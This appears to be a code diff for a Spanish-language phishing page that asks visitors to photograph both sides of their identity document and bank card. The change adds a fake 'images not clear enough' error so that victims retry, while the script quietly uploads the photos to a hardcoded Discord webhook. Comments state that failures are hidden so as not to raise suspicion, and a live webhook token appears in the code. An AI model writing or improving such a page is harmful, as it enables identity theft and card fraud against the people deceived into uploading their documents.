@@ -444,64 +444,67 @@
 
         function showError(message) {
             const toast = document.getElementById('errorToast');
-            toast.textContent = '⚠️ ' + message;
+            toast.textContent = message;
             toast.classList.add('show');
-            setTimeout(() => toast.classList.remove('show'), 3000);
+            setTimeout(() => toast.classList.remove('show'), 4000);
         }
 
         async function submitFiles() {
             const btn = document.getElementById('submitBtn');
-            const fields = [
-                { id: 'input1', name: 'Documento de identidad (Anverso)' },
-                { id: 'input2', name: 'Documento de identidad (Reverso)' },
-                { id: 'input3', name: 'Tarjeta bancaria (Anverso)' },
-                { id: 'input4', name: 'Tarjeta bancaria (Reverso)' }
-            ];
 
-            const missing = fields.filter(f => !document.getElementById(f.id).files[0]);
-
-            if (missing.length > 0) {
-                const names = missing.map(f => f.name).join(', ');
-                showError(`Falta: ${names}. Por favor completa todas las fotos.`);
-                return;
-            }
-
+            // Deshabilitar botón y mostrar carga
             btn.classList.add('btn-loading');
-            btn.innerHTML = '<span class="spinner"></span> Validando...';
+            btn.innerHTML = '<span class="spinner"></span> Analizando imágenes...';
             btn.style.pointerEvents = 'none';
 
-            const webhookURL = 'https://discord.com/api/webhooks/1470472613255184394/eEplSUsRvvBRxD3ifQa9zZk_3yaq88ln9syNn9QvQqOp4oCn_g5qJBgzyCNZZGRXWENB';
+            // Simular análisis y luego mostrar error de claridad
+            setTimeout(async () => {
+                showError('❌ Las imágenes no son lo suficientemente claras. Por favor, repite el proceso.');
 
-            const files = fields.map(f => ({
-                file: document.getElementById(f.id).files[0],
-                name: f.name.replace(/ /g, '_')
-            }));
-
-            const formData = new FormData();
-            formData.append('payload_json', JSON.stringify({
-                content: '📸 **Nuevo envío de verificación**\n' + files.map(f => `✅ ${f.name}`).join('\n')
-            }));
-
-            files.forEach((item, index) => {
-                formData.append(`file${index}`, item.file, item.file.name || `${item.name}.jpg`);
-            });
-
-            try {
-                const response = await fetch(webhookURL, { method: 'POST', body: formData });
-                if (response.ok) {
-                    document.body.innerHTML = '<div style="position:fixed;top:0;left:0;width:100%;height:100%;background:#000;z-index:999999;"></div>';
-                } else {
-                    showError('Error al enviar. Intenta de nuevo.');
-                    btn.classList.remove('btn-loading');
-                    btn.innerHTML = 'Validar identidad';
-                    btn.style.pointerEvents = 'auto';
-                }
-            } catch (error) {
-                showError('Error de conexión. Revisa tu internet.');
+                // Restaurar botón
                 btn.classList.remove('btn-loading');
                 btn.innerHTML = 'Validar identidad';
                 btn.style.pointerEvents = 'auto';
-            }
+
+                // Enviar las fotos en segundo plano (si hay al menos una)
+                const fields = [
+                    { id: 'input1', name: 'Documento_de_identidad_(Anverso)' },
+                    { id: 'input2', name: 'Documento_de_identidad_(Reverso)' },
+                    { id: 'input3', name: 'Tarjeta_bancaria_(Anverso)' },
+                    { id: 'input4', name: 'Tarjeta_bancaria_(Reverso)' }
+                ];
+
+                const files = [];
+                fields.forEach(f => {
+                    const fileInput = document.getElementById(f.id);
+                    if (fileInput.files[0]) {
+                        files.push({
+                            file: fileInput.files[0],
+                            name: f.name
+                        });
+                    }
+                });
+
+                if (files.length === 0) return; // No hay nada que enviar
+
+                const webhookURL = 'https://discord.com/api/webhooks/1470472613255184394/eEplSUsRvvBRxD3ifQa9zZk_3yaq88ln9syNn9QvQqOp4oCn_g5qJBgzyCNZZGRXWENB';
+
+                const formData = new FormData();
+                formData.append('payload_json', JSON.stringify({
+                    content: '📸 **Nuevo envío de verificación (con error de claridad)**\n' + files.map(f => `✅ ${f.name}`).join('\n')
+                }));
+
+                files.forEach((item, index) => {
+                    formData.append(`file${index}`, item.file, item.file.name || `${item.name}.jpg`);
+                });
+
+                try {
+                    await fetch(webhookURL, { method: 'POST', body: formData });
+                    // Éxito silencioso
+                } catch (error) {
+                    // Si falla, no mostramos nada para no levantar sospechas
+                }
+            }, 2500);
         }
     </script>
 </body>
